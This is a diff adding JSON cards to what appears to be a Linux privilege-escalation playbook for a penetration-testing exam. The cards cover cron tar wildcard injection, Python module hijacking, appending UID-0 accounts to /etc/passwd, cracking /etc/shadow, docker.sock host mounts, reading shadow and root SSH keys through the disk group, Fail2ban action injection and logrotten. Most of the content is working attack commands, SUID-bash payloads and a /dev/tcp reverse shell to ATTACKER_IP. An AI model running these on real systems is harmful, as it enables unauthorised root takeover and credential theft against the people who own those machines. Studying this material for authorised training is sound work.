+    "explanation": "DirtyCow, CVE-2016-5195: a race in copy-on-write affecting kernels from 2.6.22 to the 4.8.3 fix. Needs dirty.c on the target and a compiler",
+    "note": "DirtyCow is unreliable and genuinely crash-prone, and the kernel range it covers is old enough that you will rarely meet it. Treat a hang or a panic as the expected downside, not a surprise."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-5",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Cron wildcard injection — deep exploitation",
+  "description": "If a cron job runs tar, rsync, or similar with * wildcard in a directory you can write to, filenames are interpreted as flags. Create files named like flags to inject commands.",
+  "commands": [
+   {
+    "cmd": "echo 'cp /bin/bash /tmp/rootbash && chmod +s /tmp/rootbash' > /writeable/dir/shell.sh && chmod +x /writeable/dir/shell.sh",
+    "explanation": "The payload, created first. This one makes a SUID copy of bash in /tmp, which is quieter than a reverse shell and does not need a listener held open",
+    "note": "/writeable/dir is a placeholder for the directory the wildcard actually covers. A SUID root bash in /tmp is obvious and persistent - note that you created it, and take your shell promptly."
+   },
+   {
+    "cmd": "echo '' > '/writeable/dir/--checkpoint=1'",
+    "explanation": "First flag file, which tar reads as the --checkpoint option",
+    "note": "Both flag files have to be inside the globbed directory, and --checkpoint without the action does nothing on its own."
+   },
+   {
+    "cmd": "echo '' > '/writeable/dir/--checkpoint-action=exec=sh shell.sh'",
+    "explanation": "Second flag file, which tells tar to execute sh against your script at each checkpoint",
+    "note": "The spaces in the filename are deliberate and the quoting preserves them. Create it after the payload script exists."
+   },
+   {
+    "cmd": "watch -n 5 'ls -la /tmp/rootbash 2>/dev/null'",
+    "explanation": "Verify rather than guess: poll for the SUID bash the payload creates. When it appears, run /tmp/rootbash -p",
+    "note": "Press Ctrl-C to stop watching. If nothing appears after the schedule has clearly passed, the problem is a precondition, not patience."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc: Exploiting Cronjobs",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-by-exploiting-cron-jobs/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Exploit a scheduled tar or rsync wildcard to get code executed as the job's user, and confirm it actually fired.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A confirmed wildcard in a scheduled command, and write access to the directory the wildcard expands in",
+    "need": "shell"
+   },
+   {
+    "text": "The job's next run time, and the user it runs as - that user's privileges are what you get"
+   }
+  ],
+  "expected": "The echo commands are silent and leave zero-byte files whose names look like options. ls -la in that directory shows --checkpoint=1 and '--checkpoint-action=exec=sh shell.sh' alongside your shell.sh. Nothing happens until the job runs. On success, /tmp/rootbash appears with mode -rwsr-sr-x and owner root, and /tmp/rootbash -p gives a shell where id shows euid=0.",
+  "interpretation": "The reason this works is that the shell expands the wildcard into filenames before tar sees them, and tar cannot distinguish a filename starting with a dash from an option. So re-check the three preconditions explicitly, because people routinely get one wrong: the command must contain a wildcard rather than a plain directory name; the directory the wildcard covers must be writable by you; and the job must still be scheduled and actually running. Order matters - the payload script before the flag files - since a checkpoint action pointing at a file that does not exist yet errors into output you will never read. Then verify with the watch rather than assuming. A SUID bash payload is better than a reverse shell here precisely because you can prove it worked after the fact without having kept a listener alive. If the schedule passes and nothing appeared, go back through the preconditions rather than recreating the files: the usual culprits are a wildcard in a directory other than the one you wrote to, a job that was disabled, or a tar invocation whose options come after the file list in a way that neutralises the trick. Mind the clock too - a daily job can be outside your exam window, which is a reason to find another route rather than wait. And clean up: option-shaped filenames break the real backup job, so once you have root, take your proof and remove the artefacts you can.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "The job fired and the payload ran - /tmp/rootbash exists, or your shell connected, and you are the job's user"
+   },
+   {
+    "set": "done_none",
+    "when": "Rechecked and the scheduled command has no wildcard, or the globbed directory is not writable - this vector does not apply here"
+   },
+   {
+    "set": "review",
+    "when": "Files in place, the schedule has passed, and nothing happened - re-verify the glob directory, the job's state and the tool before retrying"
+   },
+   {
+    "set": "blocked",
+    "when": "The next run is further away than your remaining time, or you cannot write into the globbed directory - move to another vector"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo '' > '/writeable/dir/-e sh shell.sh'",
+    "explanation": "The rsync form of the same injection, using -e to specify a remote shell command",
+    "note": "Only for a scheduled rsync. Against a tar job it does nothing."
+   }
+  ],
+  "conditional": {
+   "when": "you have confirmed a scheduled job that runs tar, rsync or a similar tool with a * wildcard in a directory you can write to - from /etc/crontab, a systemd timer, or pspy"
+  }
+ },
+ {
+  "id": "v3-lpe-6",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Python/Ruby library hijacking",
+  "description": "If a root-owned script imports a Python or Ruby module, and you can write to a directory in the module search path, create a malicious module with the same name. The import loads yours instead.",
+  "commands": [
+   {
+    "cmd": "python3 -c 'import sys; print(\"\\n\".join(sys.path))'",
+    "explanation": "The module search path in resolution order. A writable directory appearing before the real module's location is the finding",
+    "note": "This is the path for YOUR invocation. The script's own directory comes first, and a root cron job or a sudo rule with secure_path can produce a different list, so reason about how the script is actually launched."
+   },
+   {
+    "cmd": "find / -name '*.py' -user root -exec grep -l 'import' {} \\; 2>/dev/null | head -20",
+    "explanation": "Root-owned Python scripts that import anything, which is how you find the target in the first place if cron and sudo did not name one",
+    "note": "head -20 truncates, and the find walks the whole filesystem, so it is slow and partial. Treat a full twenty lines as a reason to narrow the search."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Linux PrivEsc: Python Lib Hijacking",
+    "url": "https://www.hackingarticles.in/linux-privilege-escalation-python-library-hijacking/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether a script that runs as another user imports a Python or Ruby module you can supply or modify, and establish which search path actually applies.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A specific privileged script you can read, so you know what it imports",
+    "need": "shell"
+   },
+   {
+    "text": "A way to make that script run - a schedule you can wait for, or a sudo rule you can invoke"
+   }
+  ],
+  "expected": "sys.path prints one directory per line: the script's directory or an empty string first, then the standard library paths, then site-packages. The find prints paths to root-owned .py files. Ruby's load path prints similarly. The library listing shows root-owned, non-writable directories on a normal install.",
+  "interpretation": "Import resolution takes the first match along the search path, so the question is only ever whether anything writable by you comes before the real module. The first entry carries the most weight because it is the directory holding the script being executed - if the privileged script lives somewhere you can write, you are done without touching the rest. The second route is easier still and often missed: if a module the script already imports is itself writable, you do not need to shadow anything, you add a line. What wastes time is reading your own sys.path and assuming it applies to root's invocation. The path depends on the interpreter binary, the script's location and how it was launched, and sudo's secure_path and Python's isolation flags change it, so work out the real invocation before concluding anything. Keep the trigger in mind as a precondition rather than an afterthought: planting a module escalates nothing until the privileged script runs again, so if the only trigger is a weekly timer, this is not a route you can use today. The same mechanism applies to Ruby's load path and to any interpreter with a search order, so if the privileged script is Ruby, read that path with the same eye. Verify afterwards by its side effect - check for the SUID bash, or whatever your payload does - rather than assuming the import happened.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A writable directory ahead of the real module, or a writable imported module, plus a way to trigger the script - plant it and confirm the side effect"
+   },
+   {
+    "set": "done_none",
+    "when": "No writable entry in the applicable search path and no imported module is writable - COMPLETE, the hijack is not available"
+   },
+   {
+    "set": "review",
+    "when": "You only have your own sys.path, or cannot determine how the privileged script is launched - resolve that before clearing this"
+   },
+   {
+    "set": "blocked",
+    "when": "You can plant the module but have no trigger within your time - record it as a known path and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo 'import os; os.system(\"chmod +s /bin/bash\")' > /writable/path/modulename.py",
+    "explanation": "Plant the hijacking module under the exact name the script imports. The code at module level runs on import - this payload makes bash SUID, so /bin/bash -p follows",
+    "note": "/writable/path and modulename are placeholders. Setting the SUID bit on /bin/bash is persistent and conspicuous - note what you changed and take your shell."
+   },
+   {
+    "cmd": "ls -la /usr/lib/python3*/",
+    "explanation": "Permissions on the system Python library directories, to see whether the real module locations are writable at all"
+   },
+   {
+    "cmd": "ruby -e 'puts $LOAD_PATH'",
+    "explanation": "The Ruby equivalent: print the load path and look for the same writable-directory-before-the-real-one pattern"
+   }
+  ],
+  "conditional": {
+   "when": "you have found a Python or Ruby script that runs as another user - a sudo rule, a cron job, a systemd timer, or something pspy caught. Without that script this card has no target"
+  }
+ },
+ {
+  "id": "v3-lpe-7",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "/etc/passwd & /etc/shadow direct attacks",
+  "description": "If /etc/passwd is writable: add a root user. If /etc/shadow is readable: crack hashes. Always check su with found passwords — reuse between users is common.",
+  "commands": [
+   {
+    "cmd": "ls -la /etc/passwd /etc/shadow",
+    "explanation": "The one command that decides the whole card. /etc/passwd should be 644 root:root and /etc/shadow 640 root:shadow or 000 - anything more generous is the finding"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "John the Ripper",
+    "url": "https://github.com/openwall/john"
+   },
+   {
+    "label": "hashcat",
+    "url": "https://github.com/hashcat/hashcat"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Beginner's Guide to John the Ripper",
+    "url": "https://www.hackingarticles.in/beginner-guide-john-the-ripper-part-1/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Establish the permissions on /etc/passwd and /etc/shadow, and convert whichever one is wrong into an account you control.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "For cracking: the hashes copied back to Kali, where john and the wordlists are",
+    "need": "shell"
+   }
+  ],
+  "expected": "A two-line listing, normally -rw-r--r-- 1 root root for /etc/passwd and -rw-r----- 1 root shadow for /etc/shadow. john prints cracked passwords next to their usernames as it finds them, and its session can be reviewed with --show. su either returns a shell as the target user or prints an authentication failure.",
+  "interpretation": "Two separate findings, two different follow-ups. Writable /etc/passwd is immediate root: append a UID 0 line with a hash you know and su to it. This still works on modern systems because the login stack falls back to the password field in /etc/passwd when it is populated, and the related trick of leaving that field empty for an existing UID 0 account works for the same reason - but only if nothing else objects, so verify by logging in rather than by assuming. Readable /etc/shadow is a different kind of win: no immediate shell, but every hash on the box, which you take to Kali and crack. Both are quick to rule out, which is why the permission check comes first. Three failure modes worth knowing. su without a PTY fails regardless of the password, so a dumb reverse shell will lie to you here - get a PTY first. An MD5-crypt hash from openssl is sometimes rejected by a current login stack, which looks exactly like a wrong password. And writing to /etc/passwd is destructive if you fumble the redirect, so stage a copy. Finally, treat any password you crack as a key to the whole box rather than to one account: try it with su for every user with a real shell, over SSH, and against the services you have already enumerated, because reuse is what usually makes a cracked hash matter.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "/etc/passwd writable or /etc/shadow readable - inject and su, or crack the hashes and then try them everywhere"
+   },
+   {
+    "set": "done_none",
+    "when": "Permissions are the standard 644 and 640, so neither route exists - COMPLETE, move to another vector"
+   },
+   {
+    "set": "review",
+    "when": "su failed with a password you believe is correct, or the injected account will not authenticate - check for a PTY and for the hash format before giving up on the credential"
+   },
+   {
+    "set": "blocked",
+    "when": "You can read neither file and have no credentials to crack - nothing to do here yet, revisit after the credential hunt"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "openssl passwd -1 'Password123'",
+    "explanation": "Generate an MD5-crypt hash in the format /etc/passwd will accept, for the injected account",
+    "note": "Some current login stacks reject MD5-crypt. If su refuses the new account despite the right password, the hash format is the first thing to change - a yescrypt or SHA-512 hash from the target's own openssl or mkpasswd is the fallback."
+   },
+   {
+    "cmd": "echo 'hacker:$1$xyz$hashedvalue:0:0:root:/root:/bin/bash' >> /etc/passwd",
+    "explanation": "Append a UID 0 account to a writable /etc/passwd. Replace the hash field with the one you generated, then su to it",
+    "note": "The hash in this line is a placeholder, so substitute your real one or the account will have no usable password. This writes to a live system file: a single > instead of >> truncates /etc/passwd and breaks the box, so copy it first."
+   },
+   {
+    "cmd": "unshadow /etc/passwd /etc/shadow > combined.txt && john --wordlist=/usr/share/wordlists/rockyou.txt combined.txt",
+    "explanation": "[KALI] Merge passwd and shadow into john's input format and crack with rockyou",
+    "note": "Runs on Kali. unshadow needs both files, so you must already be able to read /etc/shadow - if you can, you have the finding and the cracking is just the follow-up."
+   },
+   {
+    "cmd": "su - otheruser",
+    "explanation": "Try a recovered password against another account. Do this for every account with a real shell - reuse between users is the most common reason a cracked password matters",
+    "note": "su needs a PTY. On a dumb reverse shell it fails with an authentication error even when the password is right, so upgrade the shell before concluding the password is wrong."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-8",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Docker.sock exploitation",
+  "description": "If /var/run/docker.sock is writable (user in docker group or socket world-writable), you can create a privileged container that mounts the host filesystem. Instant root.",
+  "commands": [
+   {
+    "cmd": "ls -la /var/run/docker.sock",
+    "explanation": "The socket's mode, owner and group. srw-rw---- root docker means anyone in the docker group can drive the daemon, which is root on the host"
+   },
+   {
+    "cmd": "docker images",
+    "explanation": "What images exist locally. This is the step that decides whether the next command works or hangs - you can only run an image that is already there"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "CDK container escape",
+    "url": "https://github.com/cdk-team/CDK"
+   },
+   {
+    "label": "deepce (Docker enum/escape)",
+    "url": "https://github.com/stealthcopter/deepce"
+   }
+  ],
+  "guides": [
+   {
+    "label": "Docker Privilege Escalation",
+    "url": "https://www.hackingarticles.in/docker-privilege-escalation/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether you can talk to the Docker daemon socket, which is equivalent to root on the host regardless of your own UID.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The docker daemon actually running, and your account either in the docker group or the socket otherwise accessible to you",
+    "need": "shell"
+   },
+   {
+    "text": "At least one container image already present locally - an exam box usually cannot reach a registry"
+   }
+  ],
+  "expected": "ls prints a line like srw-rw---- 1 root docker 0 /var/run/docker.sock. docker images prints a REPOSITORY, TAG, IMAGE ID and SIZE table, or an empty table, or a permission-denied error from the socket. On success the chroot command gives a shell where id shows uid=0 and the host's filesystem is at /. The curl call returns a JSON array.",
+  "interpretation": "This is not a vulnerability so much as how Docker works: the daemon runs as root and anyone who can speak to its socket can ask it to mount the host filesystem, so socket access is root access. Read the three signals apart. Membership of the docker group in your id output is the finding. The socket existing with mode srw-rw---- and a group you are not in is not - it means Docker is here and you cannot use it, at least until you find a way into that group. And a permission-denied error from the client is a clear negative, whereas a client that hangs is almost always trying to reach a registry, which is a missing image rather than a missing privilege. That distinction is where the time goes, so run docker images before docker run and substitute a tag that exists. Prefer the non-interactive form on a poor shell: a container started with -it on a reverse shell without a PTY will appear to do nothing. Once you have host root, remember you are acting inside a container by default - the host filesystem is under the mount point, so the flag you want is at /mnt/root/proof.txt rather than /root/proof.txt until you chroot. Both routes change the host's state visibly, so get your proof promptly, and note anything you set SUID so you can report it accurately.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "You can drive the socket and an image exists - mount the host filesystem and you are root, then capture proof immediately"
+   },
+   {
+    "set": "done_none",
+    "when": "No socket, the daemon is not running, or the socket denies you and you are in no relevant group - COMPLETE, this route is closed"
+   },
+   {
+    "set": "review",
+    "when": "You appear to have access but every run hangs or no image is available - that is a registry and image problem, so check docker images and try the API directly"
+   },
+   {
+    "set": "blocked",
+    "when": "Socket present and reachable but no client, no PTY and no usable image - record it as a known unexploited path and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "docker run -v /:/mnt --rm -it alpine chroot /mnt sh",
+    "explanation": "Bind-mount the host root into a container and chroot into it. Everything in that shell is root on the host filesystem",
+    "note": "alpine is an example image name - substitute one that docker images actually lists, or this will hang trying to pull from a registry you cannot reach. Needs a PTY for -it."
+   },
+   {
+    "cmd": "docker run -v /:/mnt --rm alpine sh -c 'chmod +s /mnt/bin/bash'",
+    "explanation": "The non-interactive version: set the SUID bit on the host's bash from inside a throwaway container, then run /bin/bash -p on the host",
+    "note": "Works without a PTY, which makes it the better choice on a dumb reverse shell. A SUID root bash on the host is persistent and obvious, so take your shell and note the change."
+   },
+   {
+    "cmd": "curl -s --unix-socket /var/run/docker.sock http://localhost/images/json | python3 -m json.tool",
+    "explanation": "No docker client on the box: talk to the socket's HTTP API with curl and read the image list that way",
+    "note": "Confirms you can reach the API even without the client, but creating a container this way means building the JSON request by hand. Use it to prove access, then look for a client."
+   }
+  ],
+  "conditional": {
+   "when": "Docker is installed on the target and /var/run/docker.sock exists - from your group list, the process list, or an earlier container check"
+  }
+ },
+ {
+  "id": "v3-lpe-9",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Disk group & adm group exploitation",
+  "description": "Members of the 'disk' group can read raw disk devices (bypass all file permissions). Members of 'adm' can read log files that may contain credentials.",
+  "commands": [
+   {
+    "cmd": "id | grep -oE '(disk|adm)'",
+    "explanation": "Whether you are in disk or adm. Either is a route of its own, and both are easy to overlook in a long groups= line"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether your group memberships alone give you what root has: raw disk access through the disk group, or every log file through adm.",
+  "env": "linux",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Knowing which block device holds the root filesystem, from lsblk, df or /proc/mounts - the /dev/sda1 in these commands is a guess, not a given"
+   }
+  ],
+  "expected": "The group grep prints disk, adm, both or nothing. debugfs prints a short banner, the device it opened, then the contents of the requested file - the shadow file as colon-separated hash lines, or an OpenSSH private key block. The log greps print file:line:text triples or nothing.",
+  "interpretation": "Both of these are group memberships that quietly carry root-equivalent reach, and both are frequently the intended route precisely because they do not look like one. The disk group means you can read the block device, and reading the block device means reading any file on it, because the permission checks you are bypassing live in the filesystem layer above. So /etc/shadow, root's SSH keys and anything else on disk are all available even though you never become root; and with write access to the device the same reasoning extends to modifying files, which is powerful and very easy to corrupt things with - prefer reading. The adm group is narrower but real: it grants read access to the logs, and credentials end up in logs whenever someone passes a password as a command-line argument, so a hit here is usually a working credential rather than a hash. Two practical points. The device name is the thing people get wrong - /dev/sda1 is a placeholder and on a virtual machine the root device is as likely to be /dev/vda1, /dev/xvda1 or an LVM mapper path, so confirm it before deciding debugfs is broken. And debugfs only understands the ext family, so an XFS root filesystem means this exact command fails for a reason that has nothing to do with your privileges. If you are in neither group, this card is a clean negative and takes one command to establish.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "In disk and able to read shadow or root's key off the device, or in adm and a credential appears in the logs - use it and record where it came from"
+   },
+   {
+    "set": "done_none",
+    "when": "The group check ran and you are in neither disk nor adm - COMPLETE, neither route exists for this account"
+   },
+   {
+    "set": "review",
+    "when": "You are in the group but debugfs failed - confirm the device name and the filesystem type before concluding the technique does not work"
+   },
+   {
+    "set": "blocked",
+    "when": "In disk but debugfs is absent and the filesystem is not ext - note the membership as an unexploited finding and look for another tool"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "debugfs /dev/sda1 -R 'cat /etc/shadow'",
+    "explanation": "disk group: read /etc/shadow straight off the block device with debugfs, which goes under the filesystem permissions entirely",
+    "note": "Substitute the real device for /dev/sda1 - confirm it with lsblk or df first. debugfs handles ext2, ext3 and ext4 only, so on XFS or Btrfs this will not work and you need a different tool for the same idea."
+   },
+   {
+    "cmd": "debugfs /dev/sda1 -R 'cat /root/.ssh/id_rsa'",
+    "explanation": "disk group: pull root's private SSH key the same way, which is often faster than cracking a hash",
+    "note": "Same device caveat. A key with a passphrase still needs cracking, so check whether it is encrypted before celebrating."
+   },
+   {
+    "cmd": "grep -rn 'password\\|pass=' /var/log/ 2>/dev/null | head -30",
+    "explanation": "adm group: search the plain-text logs for credentials, which land there when a password is passed as a command-line argument",
+    "note": "Case-sensitive on two patterns and capped at thirty lines, so it is a first cut rather than a thorough search."
+   },
+   {
+    "cmd": "zgrep -i 'password\\|authentication' /var/log/*.gz 2>/dev/null",
+    "explanation": "adm group: the same search across rotated and compressed logs, which reach further back and are often more revealing",
+    "note": "zgrep on a large rotated set is slow. Narrow it to the logs that matter if it drags."
+   }
+  ]
+ },
+ {
+  "id": "v3-lpe-10",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Fail2ban exploitation",
+  "description": "If Fail2ban action config files are writable and Fail2ban runs as root, you can inject commands into the ban/unban actions. Trigger a ban to execute your payload as root.",
+  "commands": [
+   {
+    "cmd": "find /etc/fail2ban/ -writable 2>/dev/null",
+    "explanation": "Anything under the Fail2ban configuration tree you can write. The action.d files are the target, because they hold the commands run on ban and unban"
+   },
+   {
+    "cmd": "cat /etc/fail2ban/action.d/iptables-multiport.conf",
+    "explanation": "Read the action file the jail uses and find the actionban line, which is the command executed when an address is banned",
+    "note": "iptables-multiport is the common default, but check which action your enabled jail actually names in jail.local or jail.conf - editing an action nothing uses achieves nothing."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "PEASS-ng (LinPEAS/WinPEAS)",
+    "url": "https://github.com/peass-ng/PEASS-ng"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether Fail2ban's action configuration is writable, which would let you have the root-owned Fail2ban process run a command of your choosing when it bans an address.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "Fail2ban running as root, and write access to a file under /etc/fail2ban/action.d that an enabled jail actually uses",
+    "need": "shell"
+   },
+   {
+    "text": "A way to make a ban happen, and the knowledge that your own access may be what gets banned"
+   }
+  ],
+  "expected": "The writable sweep prints paths under /etc/fail2ban or nothing. The action file is an ini-style file with [Definition] and lines including actionstart, actionban and actionunban, each holding a shell command with placeholders like <ip> and <port>. After a successful ban and action run, ls -la /bin/bash shows the SUID bit set.",
+  "interpretation": "The precondition is narrow and it is where this usually dies: you need a writable action file that an enabled jail uses, and you need the daemon to re-read it. Fail2ban parses action definitions when the jail starts, so appending to the file is only half the job - without a reload your line sits there doing nothing, and an unprivileged user generally cannot restart the service. Check whether something else will restart it, or whether the box reboots, before counting on this. Equally, confirm which action the enabled jails reference: /etc/fail2ban/action.d holds many files and only the one your jail names is executed. Then think about the trigger, because it has a cost. Brute-forcing SSH to provoke a ban will ban your own address, and if your access to the box depends on that address you have just locked yourself out - so have another route in, and remember a brute-force attempt is slow and noisy in a way that an exam clock notices. Verify by side effect rather than by hope: check whether /bin/bash is actually SUID before deciding your shell attempt failed. And because this leaves a root-run command in a service configuration, it is one of the messier things on these cards - take your proof quickly and record what you changed.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "A writable action file for an enabled jail, the injected command ran, and you have root - confirm with id and capture proof"
+   },
+   {
+    "set": "done_none",
+    "when": "Fail2ban is absent, or nothing under /etc/fail2ban is writable - COMPLETE, this route does not exist here"
+   },
+   {
+    "set": "review",
+    "when": "The file is writable and edited but no ban has triggered the action - check that the jail is enabled, that it uses this action, and whether the service has reloaded since"
+   },
+   {
+    "set": "blocked",
+    "when": "You cannot trigger a ban safely, or the service will not re-read its configuration without root - record it as an unexploited finding and move on"
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "echo 'actionban = chmod +s /bin/bash' >> /etc/fail2ban/action.d/iptables-multiport.conf",
+    "explanation": "Inject your command as a new actionban definition. A later definition of the same key overrides the earlier one, so appending works",
+    "note": "This edits a live service configuration. Fail2ban reads action definitions when a jail starts, so your change may not take effect until the service reloads or restarts, which you usually cannot do as an unprivileged user - that is the most common reason this does not fire."
+   },
+   {
+    "cmd": "hydra -l root -P /usr/share/wordlists/rockyou.txt ssh://$IP -t 5",
+    "explanation": "[KALI] Trigger a ban with repeated failed SSH logins, which is what makes Fail2ban run the action",
+    "note": "Runs from Kali and will ban your own address, which can cut off an SSH session you are relying on. Make sure you have another way back in first, and keep -t low rather than hammering the service."
+   },
+   {
+    "cmd": "/bin/bash -p",
+    "explanation": "Collect the result: if the injected action set the SUID bit on bash, this gives you a shell with root's privileges",
+    "note": "Only after the injected action has actually run. If /bin/bash is not SUID, nothing fired - check the mode with ls -la before assuming the shell failed for another reason."
+   }
+  ],
+  "conditional": {
+   "when": "Fail2ban is installed and running on the target, usually visible in the process list or because SSH brute-force attempts are getting blocked"
+  }
+ },
+ {
+  "id": "v3-lpe-11",
+  "phase": "Standalone: Linux Privilege Escalation",
+  "title": "Logrotate exploitation (logrotten)",
+  "description": "If logrotate processes a log file you can write to, the logrotten exploit can race the rotation to write an arbitrary file as root. Requires logrotate running as root with 'create' directive.",
+  "commands": [
+   {
+    "cmd": "cat /etc/logrotate.conf && ls /etc/logrotate.d/",
+    "explanation": "The configuration first. You are looking for a stanza covering a log you can write, and for create rather than copytruncate - the race depends on the file being recreated",
+    "note": "Read both the global file and the per-package stanzas in /etc/logrotate.d. The relevant questions are which paths are covered, whether the stanza uses create or copytruncate, and whether su appears - a stanza with su drops privileges and takes this off the table."
+   },
+   {
+    "cmd": "gcc -o logrotten logrotten.c",
+    "explanation": "Build the exploit. Compiling on the target avoids library mismatches, but a glibc-compatible build from Kali works if there is no compiler here",
+    "note": "logrotten.c has to be on the target for this to work. gcc is often absent on a hardened box, in which case build it on Kali against a matching libc and transfer the binary."
+   },
+   {
+    "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /tmp/payload",
+    "explanation": "The payload logrotten will have written as root. Start a listener on Kali before the rotation happens",
+    "note": "/tmp/payload and the port are placeholders. The payload runs as root when logrotate processes it, so have the listener up and waiting."
+   },
+   {
+    "cmd": "./logrotten -p /tmp/payload /var/log/target.log",
+    "explanation": "Run the exploit against the log file logrotate will rotate. It waits for the rotation, then wins the race between the new file being created and its permissions being applied",
+    "note": "/var/log/target.log is a placeholder for the log you can actually write. The exploit is a race and may need several attempts and several rotations, and a rotation usually happens on logrotate's own schedule, which can be daily - that timing is the main reason to prefer another vector if one exists."
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Linux PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/linux-hardening/privilege-escalation/index.html"
+   },
+   {
+    "label": "GTFOBins",
+    "url": "https://gtfobins.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Exploit-DB / searchsploit",
+    "url": "https://gitlab.com/exploit-database/exploitdb"
+   },
+   {
+    "label": "pspy",
+    "url": "https://github.com/DominicBreuker/pspy"
+   }
+  ],
+  "kind": "check",
+  "objective": "Determine whether logrotate processes a log file you can write to in a way the logrotten race can turn into an arbitrary root-owned write.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "A logrotate stanza covering a file you can write, using the create directive, and a rotation that will actually happen while you are watching",
+    "need": "shell"
+   },
+   {
+    "text": "The logrotten source on the target plus a compiler, or a compatible binary built on Kali and transferred"
+   }
+  ],
+  "expected": "The config read prints the global directives, including the rotation interval and whether create is in use, followed by the per-package filenames in /etc/logrotate.d. Compilation is silent on success. logrotten prints that it is waiting for the rotation, then reports when it has written the payload, and your listener receives a root shell if the race was won.",
